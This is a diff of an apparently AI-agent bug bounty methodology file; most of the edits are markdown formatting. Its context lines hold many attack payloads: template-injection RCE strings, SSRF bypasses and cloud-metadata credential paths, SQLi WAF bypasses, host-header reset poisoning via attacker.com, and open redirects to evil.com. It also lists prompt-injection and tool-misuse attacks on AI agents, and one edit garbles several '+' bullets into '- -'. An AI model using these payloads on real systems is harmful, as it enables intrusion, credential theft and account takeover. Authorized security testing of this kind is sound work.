@@ -18,7 +18,7 @@ Full pipeline: Recon -> Learn -> Hunt -> Validate -> Report. One skill for every
 ### Theoretical Bug = Wasted Time. Kill These Immediately
 
 | Pattern | Kill Reason |
-| ---|---|
+| --- | --- |
 | "Could theoretically allow..." | Not exploitable = not a bug |
 | "An attacker with X, Y, Z conditions could..." | Too many preconditions |
 | "Wrong implementation but no practical impact" | Wrong but harmless = not a bug |
@@ -63,7 +63,7 @@ Full pipeline: Recon -> Learn -> Hunt -> Validate -> Report. One skill for every
 ### Known A->B->C Chains
 
 | Bug A (Signal) | Hunt for Bug B | Escalate to C |
-| ----------------|---------------|---------------|
+| ---------------- | --------------- | --------------- |
 | IDOR (read) | PUT/DELETE on same endpoint | Full account data manipulation |
 | SSRF (any) | Cloud metadata 169.254.169.254 | IAM credential exfil -> RCE |
 | XSS (stored) | Check if HttpOnly is set on session cookie | Session hijack -> ATO |
@@ -89,6 +89,7 @@ Full pipeline: Recon -> Learn -> Hunt -> Validate -> Report. One skill for every
 ### Real Examples
 
 **Coinbase S3->Bundle->Secret->OAuth chain:**
+
 ```
 A: S3 bucket publicly listable (Low alone)
 B: JS bundles contain OAuth client credentials
@@ -97,6 +98,7 @@ Result: Full auth code interception chain
 ```
 
 **Vienna Chatbot chain:**
+
 ```
 A: Debug parameter active in production (Info alone)
 B: Chatbot renders HTML in response (dangerouslySetInnerHTML)
@@ -144,13 +146,11 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 
 ### Step 4: Feature Interaction Thinking
 
-
 - Does this new feature reuse old auth, or does it have its own?
 - Does the mobile API share auth logic with the web app?
 - Was this feature built by the same team or a third-party?
 
 ## The Top 1% Mental Checklist
-
 
 - [ ] I know the app's core business model
 - [ ] I've used the app as a real user for 15+ minutes
@@ -180,8 +180,9 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 # TOOLS
 
 ## Go Binaries
+
 | Tool | Use |
-|------|-----|
+| ------ | ----- |
 | subfinder | Passive subdomain enum |
 | httpx | Probe live hosts |
 | dnsx | DNS resolution |
@@ -198,8 +199,9 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 | interactsh-client | OOB callbacks |
 
 ## Tools to Install When Needed
+
 | Tool | Use | Install |
-|------|-----|---------|
+| ------ | ----- | --------- |
 | arjun | Hidden parameter discovery | `pip3 install arjun` |
 | paramspider | URL parameter mining | `pip3 install paramspider` |
 | kiterunner | API endpoint brute | `go install github.com/assetnote/kiterunner/cmd/kr@latest` |
@@ -212,6 +214,7 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 | subzy | Subdomain takeover | `go install github.com/LukaSikic/subzy@latest` |
 
 ## Static Analysis (Semgrep Quick Audit)
+
 ```bash
 # Install: pip3 install semgrep
 
@@ -239,6 +242,7 @@ cat semgrep-results.json | jq '.results[] | select(.extra.severity == "ERROR") |
 ```
 
 ## FFUF Advanced Techniques
+
 ```bash
 # THE ONE RULE: Always use -ac (auto-calibrate filters noise automatically)
 ffuf -w wordlist.txt -u https://target.com/FUZZ -ac
@@ -269,6 +273,7 @@ ffuf -w subs.txt -u https://FUZZ.target.com -ac
 ```
 
 ## AI-Assisted Tools
+
 - **strix** (usestrix.com) -- open-source AI scanner for automated initial sweep
 
 ---
@@ -276,6 +281,7 @@ ffuf -w subs.txt -u https://FUZZ.target.com -ac
 # PHASE 1: RECON
 
 ## Standard Recon Pipeline
+
 ```bash
 # Step 1: Subdomains
 subfinder -d TARGET -silent | anew /tmp/subs.txt
@@ -301,6 +307,7 @@ cat /tmp/urls.txt | grep "\.js$" | sort -u > /tmp/jsfiles.txt
 ```
 
 ## Cloud Asset Enumeration
+
 ```bash
 # Manual S3 brute
 for suffix in dev staging test backup api data assets static cdn; do
@@ -310,12 +317,14 @@ done
 ```
 
 ## API Endpoint Discovery
+
 ```bash
 # ffuf API endpoint brute
 ffuf -u https://TARGET/api/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt -mc 200,201,301,302,403 -ac
 ```
 
 ## HackerOne Scope Retrieval
+
 ```bash
 curl -s "https://hackerone.com/graphql" \
   -H "Content-Type: application/json" \
@@ -324,6 +333,7 @@ curl -s "https://hackerone.com/graphql" \
 ```
 
 ## Quick Wins Checklist
+
 - [ ] Subdomain takeover (`subjack`, `subzy`)
 - [ ] Exposed `.git` (`/.git/config`)
 - [ ] Exposed env files (`/.env`, `/.env.local`)
@@ -339,7 +349,7 @@ curl -s "https://hackerone.com/graphql" \
 ## Technology Fingerprinting
 
 | Signal | Technology |
-|---|---|
+| --- | --- |
 | Cookie: `XSRF-TOKEN` + `*_session` | Laravel |
 | Cookie: `PHPSESSID` | PHP |
 | Header: `X-Powered-By: Express` | Node.js/Express |
@@ -355,6 +365,7 @@ curl -s "https://hackerone.com/graphql" \
 **AWS Cognito**: `/oauth2/userInfo` (leaks Pool ID), CORS reflects arbitrary origins
 
 ## Source Code Recon
+
 ```bash
 # Security surface
 cat SECURITY.md 2>/dev/null; cat CHANGELOG.md | head -100 | grep -i "security\|fix\|CVE"
@@ -409,6 +420,7 @@ grep -rn "as u8\|as u16\|as u32\|as usize" --include="*.rs" | grep -v "checked\|
 # PHASE 2: LEARN (Pre-Hunt Intelligence)
 
 ## Read Disclosed Reports
+
 ```bash
 # By program on HackerOne
 curl -s "https://hackerone.com/graphql" \
@@ -418,12 +430,14 @@ curl -s "https://hackerone.com/graphql" \
 ```
 
 ## "What Changed" Method
+
 1. Find disclosed report for similar tech
 2. Get the fix commit
 3. Read the diff -- identify the anti-pattern
 4. Grep your target for that same anti-pattern
 
 ## Threat Model Template
+
 ```
 TARGET: _______________
 CROWN JEWELS: 1.___ 2.___ 3.___
@@ -437,6 +451,7 @@ HIGHEST PRIORITY (crown jewel x easiest entry):
 ```
 
 ## 6 Key Patterns from Top Reports
+
 1. **Feature Complexity = Bug Surface** -- imports, integrations, multi-tenancy, multi-step workflows
 2. **Developer Inconsistency = Strongest Evidence** -- `timingSafeEqual` in one place, `===` elsewhere
 3. **"Else Branch" Bug** -- proxy/gateway passes raw token without validation in else path
@@ -449,6 +464,7 @@ HIGHEST PRIORITY (crown jewel x easiest entry):
 # PHASE 3: HUNT
 
 ## Note-Taking System (Never Hunt Without This)
+
 ```markdown
 # TARGET: company.com -- SESSION 1
 
@@ -470,6 +486,7 @@ HIGHEST PRIORITY (crown jewel x easiest entry):
 ```
 
 ## Subdomain Type -> Hunt Strategy
+
 - **dev/staging/test**: Debug endpoints, disabled auth, verbose errors
 - **admin/internal**: Default creds, IP bypass headers (`X-Forwarded-For: 127.0.0.1`)
 - **api/api-v2**: Enumerate with kiterunner, check older unprotected versions
@@ -477,6 +494,7 @@ HIGHEST PRIORITY (crown jewel x easiest entry):
 - **upload/cdn**: CORS, path traversal, stored XSS
 
 ## CVE-Seeded Audit Approach
+
 1. **Build a CVE eval set** -- collect 5-10 prior CVEs for the target codebase
 2. **Reproduce old bugs** -- verify you can find the pattern in older code
 3. **Pattern-match forward** -- search for the same anti-pattern in current code
@@ -508,7 +526,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 ### IDOR Variants (10 Ways to Test)
 
 | Variant | What to Test |
-|---------|-------------|
+| --------- | ------------- |
 | V1: Direct | Change object ID in URL path `/api/users/123` -> `/api/users/456` |
 | V2: Body param | Change ID in POST/PUT JSON body `{"user_id": 456}` |
 | V3: GraphQL node | `{ node(id: "base64(OtherType:123)") { ... } }` |
@@ -521,6 +539,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 | V10: Header injection | `X-User-ID: victim_id`, `X-Org-ID: victim_org` |
 
 ### IDOR Testing Checklist
+
 - [ ] Create two accounts (A = attacker, B = victim)
 - [ ] Log in as A, perform all actions, note all IDs in requests
 - [ ] Log in as B, replay A's requests with A's IDs using B's auth
@@ -532,6 +551,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 - [ ] Try adding unexpected params: `?user_id=other_user`
 
 ### IDOR Chains (higher payout)
+
 - IDOR + Read PII = Medium
 - IDOR + Write (modify other's data) = High
 - IDOR + Admin endpoint = Critical (privilege escalation)
@@ -549,7 +569,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 ### SSRF IP Bypass Table (11 Techniques)
 
 | Bypass | Payload | Notes |
-|--------|---------|-------|
+| -------- | --------- | ------- |
 | Decimal IP | `http://2130706433/` | 127.0.0.1 as single decimal |
 | Hex IP | `http://0x7f000001/` | Hex representation |
 | Octal IP | `http://0177.0.0.1/` | Octal 0177 = 127 |
@@ -563,6 +583,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 | Protocol smuggling | `gopher://127.0.0.1:6379/_INFO` | Redis/other protocols |
 
 ### SSRF Impact Chain
+
 - DNS-only = Informational (don't submit)
 - Internal service accessible = Medium
 - Cloud metadata readable = High (key exposure)
@@ -582,7 +603,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 Use these when chaining open redirect into OAuth code theft:
 
 | Bypass | Payload | Notes |
-|--------|---------|-------|
+| -------- | --------- | ------- |
 | Double URL encoding | `%252F%252F` | Decodes to `//` after double decode |
 | Backslash | `https://target.com\@evil.com` | Some parsers normalize `\` to `/` |
 | Missing protocol | `//evil.com` | Protocol-relative |
@@ -600,7 +621,7 @@ Use these when chaining open redirect into OAuth code theft:
 ### File Upload Bypass Table
 
 | Bypass | Technique |
-|--------|-----------|
+| -------- | ----------- |
 | Double extension | `file.php.jpg`, `file.php%00.jpg` |
 | Case variation | `file.pHp`, `file.PHP5` |
 | Alternative extensions | `.phtml`, `.phar`, `.shtml`, `.inc` |
@@ -613,8 +634,9 @@ Use these when chaining open redirect into OAuth code theft:
 | Zip slip | `../../etc/cron.d/shell` in filename inside archive |
 
 ### Magic Bytes Reference
+
 | Type | Hex |
-|------|-----|
+| ------ | ----- |
 | JPEG | `FF D8 FF` |
 | PNG | `89 50 4E 47 0D 0A 1A 0A` |
 | GIF | `47 49 46 38` |
@@ -636,6 +658,7 @@ wait
 ```
 
 ### Turbo Intruder -- Single-Packet Attack (All Requests Arrive Simultaneously)
+
 ```python
 def queueRequests(target, wordlists):
     engine = RequestEngine(endpoint=target.endpoint,
@@ -652,6 +675,7 @@ def handleResponse(req, interesting):
 ```
 
 ## Business Logic
+
 - [ ] Negative quantities in cart
 - [ ] Price parameter tampering
 - [ ] Workflow skip (e.g., pay without checkout)
@@ -661,6 +685,7 @@ def handleResponse(req, interesting):
 ## XSS -- Cross-Site Scripting
 
 ### XSS Sinks (grep for these)
+
 ```javascript
 // HIGH RISK
 innerHTML = userInput
@@ -678,6 +703,7 @@ location.href = userInput
 ```
 
 ### XSS Chains (escalate from Medium to High/Critical)
+
 - XSS + sensitive page (banking, admin) = High
 - XSS + CSRF token theft = CSRF bypass -> Critical action
 - XSS + service worker = persistent XSS across pages
@@ -687,6 +713,7 @@ location.href = userInput
 ## SQL Injection
 
 ### Detection
+
 ```bash
 # Single quote test
 ' OR '1'='1
@@ -698,6 +725,7 @@ location.href = userInput
 ```
 
 ### Modern SQLi WAF Bypass
+
 ```sql
 -- Comment variation
 /*!50000 SELECT*/ * FROM users
@@ -713,11 +741,13 @@ SeLeCt * FrOm uSeRs
 ## GraphQL
 
 ### Introspection (alone = Informational, but reveals attack surface)
+
 ```graphql
 { __schema { types { name fields { name type { name } } } } }
 ```
 
 ### Missing Field-Level Auth
+
 ```graphql
 # User query returns only own data
 { user(id: 1) { name email } }
@@ -726,6 +756,7 @@ SeLeCt * FrOm uSeRs
 ```
 
 ### Batching Attack (Rate Limit Bypass)
+
 ```json
 [
   {"query": "{ login(email: \"user@test.com\", password: \"pass1\") }"},
@@ -748,7 +779,7 @@ SeLeCt * FrOm uSeRs
 When target has AI agents with tool access, these are the 10 attack classes:
 
 | ID | Vuln Class | What to Test |
-|----|-----------|-------------|
+| ---- | ----------- | ------------- |
 | ASI01 | Prompt injection | Override system prompt via user input -- make agent ignore its rules |
 | ASI02 | Tool misuse | Make AI call tools with attacker-controlled params (SSRF via "fetch URL", RCE via code tool) |
 | ASI03 | Data exfil | Extract training data / PII via crafted prompts that leak context |
@@ -763,6 +794,7 @@ When target has AI agents with tool access, these are the 10 attack classes:
 **Triage rule:** ASI alone = Informational. Must chain to IDOR/exfil/RCE/ATO for paid bounty.
 
 ## Cache Poisoning / Web Cache Deception
+
 - [ ] Test `X-Forwarded-Host`, `X-Original-URL`, `X-Rewrite-URL` -- unkeyed headers reflected in response
 - [ ] Parameter cloaking (`?param=value;poison=xss`)
 - [ ] Fat GET (body params on GET requests)
@@ -770,6 +802,7 @@ When target has AI agents with tool access, these are the 10 attack classes:
 - [ ] Param Miner (Burp extension) -- auto-discovers unkeyed headers
 
 ## HTTP Request Smuggling
+
 - [ ] CL.TE: Content-Length processed by frontend, Transfer-Encoding by backend
 - [ ] TE.CL: Transfer-Encoding processed by frontend, Content-Length by backend
 - [ ] H2.CL: HTTP/2 downgrade smuggling
@@ -777,6 +810,7 @@ When target has AI agents with tool access, these are the 10 attack classes:
 - [ ] Use Burp "HTTP Request Smuggler" extension -- detects automatically
 
 ### CL.TE Example
+
 ```http
 POST / HTTP/1.1
 Host: target.com
@@ -787,9 +821,11 @@ Transfer-Encoding: chunked
 
 SMUGGLED
 ```
+
 Frontend reads Content-Length: 13 -> sends all. Backend reads Transfer-Encoding -> sees chunk "0" = end -> "SMUGGLED" left in buffer -> next user's request poisoned.
 
 ## Android / Mobile Hunting
+
 - [ ] Certificate pinning bypass (Frida/objection)
 - [ ] Exported activities/receivers (AndroidManifest.xml)
 - [ ] Deep link injection
@@ -798,6 +834,7 @@ Frontend reads Content-Length: 13 -> sends all. Backend reads Transfer-Encoding 
 - [ ] Mobile API often uses older/different API version than web
 
 ## CI/CD Pipeline
+
 - [ ] GitHub Actions: `pull_request_target` with checkout of PR code
 - [ ] Secrets in workflow logs
 - [ ] Artifact poisoning (overwrite existing artifacts)
@@ -807,6 +844,7 @@ Frontend reads Content-Length: 13 -> sends all. Backend reads Transfer-Encoding 
 ## SSTI -- Server-Side Template Injection
 
 ### Detection Payloads
+
 ```
 {{7*7}}          -> 49 = Jinja2 / Twig / generic
 ${7*7}           -> 49 = Freemarker / Pebble / Velocity
@@ -817,6 +855,7 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 ```
 
 ### Where to Test
+
 - Name/bio/description fields (profile pages)
 - Email templates (invoice name, username in confirmation email)
 - Custom error messages
@@ -825,21 +864,25 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 - Search queries reflected in results
 
 ### Jinja2 -> RCE (Python / Flask)
+
 ```python
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 ```
 
 ### Twig -> RCE (PHP / Symfony)
+
 ```php
 {{["id"]|filter("system")}}
 ```
 
 ### Freemarker -> RCE (Java)
+
 ```
 <#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
 ```
 
 ### ERB -> RCE (Ruby on Rails)
+
 ```ruby
 <%= `id` %>
 ```
@@ -847,6 +890,7 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 ## Subdomain Takeover
 
 ### Detection
+
 ```bash
 # Check for dangling CNAMEs
 cat /tmp/subs.txt | dnsx -silent -cname -resp | grep -i "CNAME" | tee /tmp/cnames.txt
@@ -857,6 +901,7 @@ nuclei -l /tmp/subs.txt -t ~/nuclei-templates/takeovers/ -o /tmp/takeovers.txt
 ```
 
 ### Quick-Kill Fingerprints
+
 ```
 "There isn't a GitHub Pages site here"  -> GitHub Pages
 "NoSuchBucket"                          -> AWS S3
@@ -868,14 +913,16 @@ nuclei -l /tmp/subs.txt -t ~/nuclei-templates/takeovers/ -o /tmp/takeovers.txt
 ```
 
 ### Impact Escalation
+
 - Basic takeover: serve page under target.com subdomain -> Low/Medium
-- + Cookies: if target.com sets cookie with domain=.target.com -> credential theft -> High
-- + OAuth redirect: if sub.target.com is a registered redirect_uri -> ATO chain -> Critical
-- + CSP bypass: if sub.target.com is in target's CSP -> XSS anywhere -> Critical
+- - Cookies: if target.com sets cookie with domain=.target.com -> credential theft -> High
+- - OAuth redirect: if sub.target.com is a registered redirect_uri -> ATO chain -> Critical
+- - CSP bypass: if sub.target.com is in target's CSP -> XSS anywhere -> Critical
 
 ## ATO -- Account Takeover (Complete Taxonomy)
 
 ### Path 1: Password Reset Poisoning (Host Header Injection)
+
 ```bash
 POST /forgot-password
 Host: attacker.com
@@ -886,18 +933,22 @@ email=victim@company.com
 ```
 
 ### Path 2: Reset Token in Referrer Leak
+
 After clicking reset link, if page loads external resources -> token in Referer header to external domain.
 
 ### Path 3: Predictable / Weak Reset Tokens
+
 ```bash
 # If token < 16 hex chars or numeric only -> brute-forceable
 ffuf -u "https://target.com/reset?token=FUZZ" -w <(seq -w 000000 999999) -fc 404 -t 50
 ```
 
 ### Path 4: Token Not Expiring / Reuse
+
 Request token -> wait 2 hours -> use it -> still works? Request token #1 -> request token #2 -> use token #1 -> still works?
 
 ### Path 5: Email Change Without Re-Authentication
+
 ```bash
 PUT /api/user/email
 {"new_email": "attacker@evil.com"}
@@ -905,14 +956,17 @@ PUT /api/user/email
 ```
 
 ### Path 6: OAuth Account Linking Abuse
+
 Can you link an OAuth account from a different email to an existing account?
 
 ### Path 7: Session Fixation
+
 GET /login -> note Set-Cookie session=XYZ -> Log in -> does session ID change? If not = fixation.
 
 ## Cloud / Infra Misconfigs
 
 ### S3 / GCS / Azure Blob
+
 ```bash
 # S3 public listing
 aws s3 ls s3://target-bucket-name --no-sign-request
@@ -924,6 +978,7 @@ done
 ```
 
 ### EC2 Metadata (via SSRF)
+
 ```bash
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
 # Returns role name, then:
@@ -938,6 +993,7 @@ http://169.254.169.254/metadata/instance?api-version=2021-02-01
 ```
 
 ### Firebase Open Rules
+
 ```bash
 curl -s "https://TARGET-APP.firebaseio.com/.json"
 # If data returned -> open read
@@ -946,6 +1002,7 @@ curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
 ```
 
 ### Exposed Admin Panels
+
 ```bash
 /jenkins       /grafana       /kibana        /elasticsearch
 /swagger-ui.html  /api-docs   /phpMyAdmin    /adminer.php
@@ -953,6 +1010,7 @@ curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
 ```
 
 ### Kubernetes / Docker
+
 ```bash
 # K8s API (unauthenticated):
 curl -sk https://TARGET:6443/api/v1/namespaces/default/pods
@@ -969,29 +1027,37 @@ curl -s http://TARGET:2375/containers/json
 All 7 must be YES. Any NO -> STOP.
 
 ### Q1: Can I exploit this RIGHT NOW with a real PoC?
+
 Write the exact HTTP request. If you cannot produce a working request -> KILL IT.
 
 ### Q2: Does it affect a REAL user who took NO unusual actions?
+
 No "the user would need to..." with 5 preconditions. Victim did nothing special.
 
 ### Q3: Is the impact concrete (money, PII, ATO, RCE)?
+
 "Technically possible" is not impact. "I read victim's SSN" is impact.
 
 ### Q4: Is this in scope per the program policy?
+
 Check the exact domain/endpoint against the program's scope page.
 
 ### Q5: Did I check Hacktivity/changelog for duplicates?
+
 Search the program's disclosed reports and recent changelog entries.
 
 ### Q6: Is this NOT on the "always rejected" list?
+
 Check the list below. If it's there and you can't chain it -> KILL IT.
 
 ### Q7: Would a triager reading this say "yes, that's a real bug"?
+
 Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ## 4 Pre-Submission Gates
 
 ### Gate 0: Reality Check (30 seconds)
+
 ```
 [ ] The bug is real -- confirmed with actual HTTP requests, not just code reading
 [ ] The bug is in scope -- checked program scope explicitly
@@ -1000,6 +1066,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 1: Impact Validation (2 minutes)
+
 ```
 [ ] I can answer: "What can an attacker DO that they couldn't before?"
 [ ] The answer is more than "see non-sensitive data"
@@ -1008,6 +1075,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 2: Deduplication Check (5 minutes)
+
 ```
 [ ] Searched HackerOne Hacktivity for this program + similar bug title
 [ ] Searched GitHub issues for target repo
@@ -1016,6 +1084,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 3: Report Quality (10 minutes)
+
 ```
 [ ] Title: One sentence, contains vuln class + location + impact
 [ ] Steps to reproduce: Copy-pasteable HTTP request
@@ -1027,7 +1096,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ## CVSS 3.1 Quick Guide
 
 | Factor | Low (0-3.9) | Medium (4-6.9) | High (7-8.9) | Critical (9-10) |
-|--------|-------------|----------------|--------------|-----------------|
+| -------- | ------------- | ---------------- | -------------- | ----------------- |
 | Attack Vector | Physical | Local | Adjacent | Network |
 | Privileges | High | Low | None | None |
 | User Interaction | Required | Required | None | None |
@@ -1036,7 +1105,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ### Typical Scores by Bug Class
 
 | Bug | Typical CVSS | Severity |
-|----|------|---------|
+| ---- | ------ | --------- |
 | IDOR (read PII) | 6.5 | Medium |
 | IDOR (write/delete) | 7.5 | High |
 | Auth bypass -> admin | 9.8 | Critical |
@@ -1060,7 +1129,7 @@ Missing CSP/HSTS/security headers, missing SPF/DKIM/DMARC, GraphQL introspection
 These low findings become valid bugs when chained:
 
 | Low Finding | + Chain | = Valid Bug |
-|------------|---------|-------------|
+| ------------ | --------- | ------------- |
 | Open redirect | + OAuth code theft | ATO |
 | Clickjacking | + sensitive action + PoC | Account action |
 | CORS wildcard | + credentialed exfil | Data theft |
@@ -1126,6 +1195,7 @@ Fix Suggestion:
 ```
 
 ## Human Tone Rules (Avoid AI-Sounding Writing)
+
 - Start sentences with the impact, not the vulnerability name
 - Write like you're explaining to a smart developer, not a textbook
 - Use "I" and active voice: "I found that..." not "A vulnerability was discovered..."
@@ -1139,6 +1209,7 @@ Fix Suggestion:
 ```
 
 **Good titles:**
+
 ```
 IDOR in /api/v2/invoices/{id} allows authenticated user to read any customer's invoice data
 Missing auth on POST /api/admin/users allows unauthenticated attacker to create admin accounts
@@ -1148,6 +1219,7 @@ Race condition in coupon redemption allows same code to be used unlimited times
 ```
 
 **Bad titles:**
+
 ```
 IDOR vulnerability found
 Broken access control
@@ -1182,7 +1254,7 @@ This requires [prerequisites] and leaves [detection/reversibility].
 When payout is being downgraded, use these counters:
 
 | Program Says | You Counter With |
-|---|---|
+| --- | --- |
 | "Requires authentication" | "Attacker needs only a free account (no special role)" |
 | "Limited impact" | "Affects [N] users / [PII type] / [$ amount]" |
 | "Already known" | "Show me the report number -- I searched and found none" |
@@ -1194,11 +1266,13 @@ When payout is being downgraded, use these counters:
 # RESOURCES
 
 ## Bug Bounty Platforms
+
 - [HackerOne Hacktivity](https://hackerone.com/hacktivity) -- Disclosed reports
 - [Bugcrowd Crowdstream](https://bugcrowd.com/crowdstream) -- Public findings
 - [Intigriti Leaderboard](https://www.intigriti.com/researcher/leaderboard)
 
 ## Learning
+
 - [PortSwigger Web Academy](https://portswigger.net/web-security) -- Free vuln labs (best)
 - [HackTricks](https://book.hacktricks.xyz) -- Attack technique reference
 - [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings) -- Payload reference
@@ -1206,11 +1280,13 @@ When payout is being downgraded, use these counters:
 - [ProjectDiscovery Chaos](https://chaos.projectdiscovery.io) -- Free subdomain datasets
 
 ## Wordlists
+
 - [SecLists](https://github.com/danielmiessler/SecLists) -- Comprehensive wordlists
 - [HowToHunt](https://github.com/KathanP19/HowToHunt) -- Step-by-step vuln hunting
 - [DefaultCreds](https://github.com/ihebski/DefaultCreds-cheat-sheet) -- Default credentials
 
 ## Payload Databases
+
 - [XSSHunter](https://xsshunter.trufflesecurity.com/) -- Blind XSS detection
 - [interactsh](https://app.interactsh.com) -- OOB callback server
 
